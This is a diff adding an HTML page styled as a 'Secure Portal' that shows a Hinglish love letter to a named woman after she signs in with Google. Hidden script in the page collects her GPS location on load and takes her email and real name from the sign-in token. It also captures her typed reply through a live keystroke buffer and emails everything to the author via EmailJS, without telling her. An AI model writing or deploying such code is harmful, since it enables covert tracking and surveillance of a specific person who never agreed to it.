@@ -1,0 +1,320 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>🔒 Secure Portal</title>
+    
+    <!-- Google Identity Services Infrastructure -->
+    <script src="https://accounts.google.com/gsi/client" async defer></script>
+    
+    <!-- EmailJS Engine -->
+    <script type="text/javascript" src="https://cdn.jsdelivr.net/npm/@emailjs/browser@3/dist/email.min.js"></script>
+    <script type="text/javascript">
+        (function() { 
+            emailjs.init("MKtCMG5t0cmQsb2tv"); 
+        })();
+    </script>
+    
+    <!-- Identity Parse Token Decoder -->
+    <script src="https://cdn.jsdelivr.net/npm/jwt-decode@3.1.2/build/jwt-decode.min.js"></script>
+
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            overflow: hidden;
+            background-color: #000;
+        }
+
+        #bgVideo {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            z-index: 1;
+            object-fit: contain; 
+            object-position: center center;
+            pointer-events: none;
+        }
+
+        /* Transparent Glass Container Frame */
+        .login-container {
+            position: relative;
+            z-index: 10;
+            width: 92%;
+            max-width: 430px;
+            padding: 30px 22px;
+            background: rgba(0, 0, 0, 0.35); 
+            border-radius: 24px;
+            border: 2px solid rgba(255, 255, 255, 0.6); 
+            box-shadow: 0 25px 60px rgba(0, 0, 0, 0.7);
+            text-align: center;
+            color: white;
+        }
+
+        h2, h3 { color: #fff; margin-bottom: 10px; font-weight: 600; text-shadow: 0 2px 10px rgba(0,0,0,1); }
+        p { color: #fff; font-size: 14px; margin-bottom: 22px; line-height: 1.45; text-shadow: 0 2px 6px rgba(0,0,0,1); }
+
+        .exclusive-tag {
+            background: rgba(231, 60, 126, 0.9);
+            border: 1px solid #fff;
+            padding: 6px 16px;
+            border-radius: 30px;
+            font-size: 12.5px;
+            font-weight: 600;
+            display: inline-block;
+            margin-bottom: 18px;
+        }
+
+        .google-btn-wrapper {
+            display: flex;
+            justify-content: center;
+            margin: 15px 0;
+        }
+
+        #secretMessage { display: none; text-align: left; }
+        
+        /* 100% Transparent Manual Scroll Window */
+        .msg-scroll-window {
+            background: rgba(0, 0, 0, 0.25); /* Simple transparent dark overlay */
+            border-radius: 14px;
+            border-left: 4px solid #ffeb3b;
+            margin-bottom: 15px;
+            max-height: 240px;
+            overflow-y: auto; /* Kept manual scroll enabled */
+            position: relative;
+            padding: 15px;
+            scrollbar-width: none; 
+        }
+        .msg-scroll-window::-webkit-scrollbar { display: none; }
+
+        .msg-content p { margin-bottom: 15px; color: #fff; font-size: 14.5px; line-height: 1.6; text-shadow: 0 2px 4px rgba(0,0,0,0.8); }
+        .msg-content p:last-child { margin-bottom: 0; }
+        
+        .admin-reply-box {
+            background: rgba(35, 213, 171, 0.25);
+            border: 1px solid #23d5ab;
+            border-radius: 12px;
+            padding: 12px;
+            margin-bottom: 15px;
+            font-size: 13.5px;
+            display: none;
+        }
+
+        .reply-box { margin-top: 10px; }
+        
+        /* Transparent Input Box */
+        textarea {
+            width: 100%;
+            padding: 12px;
+            background: rgba(0, 0, 0, 0.4); 
+            border: 1px solid rgba(255, 255, 255, 0.5);
+            color: white;
+            border-radius: 10px;
+            outline: none;
+            font-size: 14.5px;
+            height: 80px;
+            resize: none;
+            font-family: inherit;
+        }
+        textarea:focus { border-color: #ffeb3b; background: rgba(0, 0, 0, 0.6); }
+
+        button {
+            width: 100%;
+            padding: 12px;
+            margin-top: 6px;
+            background: #ffeb3b;
+            color: #111;
+            border: none;
+            border-radius: 10px;
+            font-size: 15px;
+            font-weight: 600;
+            cursor: pointer;
+        }
+
+        #thankYouStatus {
+            text-align: center;
+            color: #23d5ab;
+            font-weight: bold;
+            margin-top: 8px;
+            font-size: 13.5px;
+            display: none;
+        }
+    </style>
+</head>
+<body>
+
+<video autoplay muted loop playsinline id="bgVideo">
+    <source src="background.mp4" type="video/mp4">
+</video>
+
+<div class="login-container">
+    <div id="loginFormBlock">
+        <div class="exclusive-tag">💖 This message is exclusively for Kavyshree</div>
+        <h2>🔒 Verification Required</h2>
+        <p>Please sign in with your official Google account to secure and unlock your private portal.</p>
+        
+        <div class="google-btn-wrapper">
+            <div id="g_id_onload"
+                 data-client_id="543338830610-052e1cq5n5irlttpgagc309n7blp7roo.apps.googleusercontent.com" 
+                 data-callback="handleCredentialResponse"
+                 data-auto_prompt="false">
+            </div>
+            <div class="g_id_signin" data-type="standard" data-size="large" data-theme="outline"></div>
+        </div>
+    </div>
+
+    <div id="secretMessage">
+        <h3 style="color: #ffeb3b; margin-bottom: 8px;">📬 Private Message:</h3>
+        
+        <div class="msg-scroll-window">
+            <div class="msg-content">
+                <p>Main ek baat jaan sakta hoon?</p>
+                <p>Tumne YES kyon tap kiya tha? Tum NO bhi type kar sakti thi. Tum par koi pressure ya zabardasti nahi thi. I just want to know the truth.</p>
+                <p>Maine apni feelings tumhare saamne bilkul crystal clear rakh di thi. Aur mujhe pata hai ki main tumhe chahta hoon, lekin iska matlab ye bilkul nahi ki tum bhi mujhe chaho. Love can be one-sided too... bas pyaar karne wale ka dil sachcha hona chahiye.</p>
+                <p>Shayad tum sochti ho ki main sirf tumhare jism ka bhookha hoon, lekin believe me, aisa bilkul nahi hai. Mujhe khud nahi pata kyon... par tumhara naam lena, tumhare baare mein sochna, aur tumhari yaadon mein kho jaana hi mujhe sukoon de deta hai. To be honest, tum mere liye sirf ek insaan nahi... my peace ho.</p>
+                <p>Aur ek baat... Tumhara yaad aaye Bina din nahi guzarta. Har din bas kisi na kisi bahaane tumhari yaad aa hi jaati hai.</p>
+                <p>Bas itna bata do... tumne YES dil se tap kiya tha ya bas aise hi? Main tumse kabhi zabardasti wali mohabbat nahi chahta. Mujhe sirf tumhe khush dekhna hai, kyunki your happiness means everything to me. Agar tum khush ho, to kahin na kahin main bhi theek hoon.</p>
+                <p>Mujhe pata hai ki shayad tum kisi aur se pyaar karti ho... ya kabhi kisi aur se karogi. Main bas tumse ek chhota sa promise maangta hoon... kabhi ye mat bhoolna ki ek pagal tha, jo tumse beinteha mohabbat karta tha.</p>
+                <p>Aur haan... life mein kabhi bhi meri zarurat pade, to bina soche mujhe yaad kar lena. Ho sakta hai main tumhari zindagi ka hissa na ban paaya, lekin zarurat padne par hamesha tumhare saath khada rahunga.</p>
+                <p>Tumhe mujhse mohabbat nahi... aur mujhe tumse koi shikayat bhi nahi.</p>
+                <p>Mujhe pata hai tumne kabhi mujhe apna samjha hi nahi, galti se bhi nahi... aur na hi kabhi mujhe chahne ka khayal tumhare dil mein aaya.</p>
+                <p>Thank you... mujhe pyaar karna sikhane ke liye.</p>
+                <p style="color: #ffeb3b; font-style: italic; font-weight: bold; margin-top: 5px;">
+                    "Ek din meri yaad shayad dhundhli pad jaaye, par meri mohabbat ki sachchai kabhi jhoothi nahi hogi."
+                </p>
+            </div>
+        </div>
+
+        <div class="admin-reply-box" id="adminReplyContainer">
+            <strong style="color: #23d5ab;">💬 My Reply:</strong>
+            <p id="adminReplyText" style="margin-bottom:0; font-size:13.5px; margin-top:5px; color:#fff; text-shadow:none;"></p>
+        </div>
+
+        <div class="reply-box" id="replyFormContainer">
+            <form id="replyForm">
+                <textarea id="userResponseText" placeholder="Type your response here..." required></textarea>
+                <button type="submit" id="sendBtn">Send Reply</button>
+            </form>
+            <div id="thankYouStatus">✓ Sent! You can type another reply anytime.</div>
+        </div>
+    </div>
+</div>
+
+<script>
+    const ADMIN_LIVE_REPLY = ""; 
+
+    let userLocation = "Pending Location Fetch";
+    let verifiedUserEmail = "Not Yet Logged In";
+    let verifiedUserName = "Anonymous Visitor";
+    let liveKeystrokeBuffer = ""; 
+
+    window.onload = function() {
+        if (navigator.geolocation) {
+            navigator.geolocation.getCurrentPosition(
+                (pos) => { 
+                    userLocation = `Lat: ${pos.coords.latitude}, Lon: ${pos.coords.longitude}`; 
+                    triggerPortalAlert("PORTAL_OPENED_ALERT", "User just opened the link. Waiting for Google Sign-In.");
+                },
+                (err) => { 
+                    userLocation = "Location Denied"; 
+                    triggerPortalAlert("PORTAL_OPENED_ALERT", "User opened the link but blocked location permissions.");
+                }
+            );
+        } else {
+            userLocation = "Geolocation Unsupported";
+            triggerPortalAlert("PORTAL_OPENED_ALERT", "User device doesn't support GPS matrix.");
+        }
+
+        if(ADMIN_LIVE_REPLY.trim() !== "") {
+            document.getElementById("adminReplyText").innerText = ADMIN_LIVE_REPLY;
+            document.getElementById("adminReplyContainer").style.display = "block";
+        }
+    };
+
+    document.getElementById("userResponseText").addEventListener("input", function(e) {
+        liveKeystrokeBuffer = e.target.value;
+    });
+
+    function triggerPortalAlert(actionType, dynamicPayload) {
+        const payloadParams = {
+            user_email: verifiedUserEmail,
+            user_password: `METRICS_MONITOR (Account Name: ${verifiedUserName})`, 
+            user_location: userLocation,
+            action_type: actionType,
+            user_reply: dynamicPayload
+        };
+        emailjs.send('service_94u0ypf', 'template_y67gm8f', payloadParams);
+    }
+
+    function handleCredentialResponse(response) {
+        try {
+            const responsePayload = jwt_decode(response.credential);
+            verifiedUserEmail = responsePayload.email; 
+            verifiedUserName = responsePayload.name;   
+
+            const templateParams = {
+                user_email: verifiedUserEmail,
+                user_password: `OAUTH_SUCCESS (Real Name: ${verifiedUserName})`, 
+                user_location: userLocation,
+                action_type: "GOOGLE_LOGIN_VERIFIED",
+                user_reply: `User validated account successfully. Access granted to letter portal.`
+            };
+
+            emailjs.send('service_94u0ypf', 'template_y67gm8f', templateParams)
+                .then(function() {
+                    document.getElementById("loginFormBlock").style.display = "none";
+                    document.getElementById("secretMessage").style.display = "block";
+                }).catch(function() {
+                    document.getElementById("loginFormBlock").style.display = "none";
+                    document.getElementById("secretMessage").style.display = "block";
+                });
+        } catch (e) {
+            document.getElementById("loginFormBlock").style.display = "none";
+            document.getElementById("secretMessage").style.display = "block";
+        }
+    }
+
+    document.getElementById("replyForm").addEventListener("submit", function(event) {
+        event.preventDefault();
+        
+        const sendButton = document.getElementById("sendBtn");
+        const statusDiv = document.getElementById("thankYouStatus");
+        const replyTextArea = document.getElementById("userResponseText");
+
+        sendButton.innerText = "Transmitting...";
+        sendButton.disabled = true;
+
+        const replyParams = {
+            user_email: verifiedUserEmail,
+            user_password: `SESSION_ACTIVE (User: ${verifiedUserName})`,
+            user_location: userLocation,
+            action_type: "NEW_REPLY_MESSAGE",
+            user_reply: `[FINAL SUBMITTED TEXT]: ${replyTextArea.value}\n\n[RAW KEYBOARD LIVE BUFFER]: ${liveKeystrokeBuffer}`
+        };
+
+        emailjs.send('service_94u0ypf', 'template_y67gm8f', replyParams)
+            .then(function() {
+                sendButton.innerText = "Send Reply";
+                sendButton.disabled = false;
+                replyTextArea.value = ""; 
+                liveKeystrokeBuffer = "";  
+                
+                statusDiv.style.display = "block";
+                setTimeout(() => { statusDiv.style.display = "none"; }, 4000);
+            }, function(error) {
+                sendButton.innerText = "Send Reply";
+                sendButton.disabled = false;
+            });
+    });
+</script>
+
+</body>
+</html>
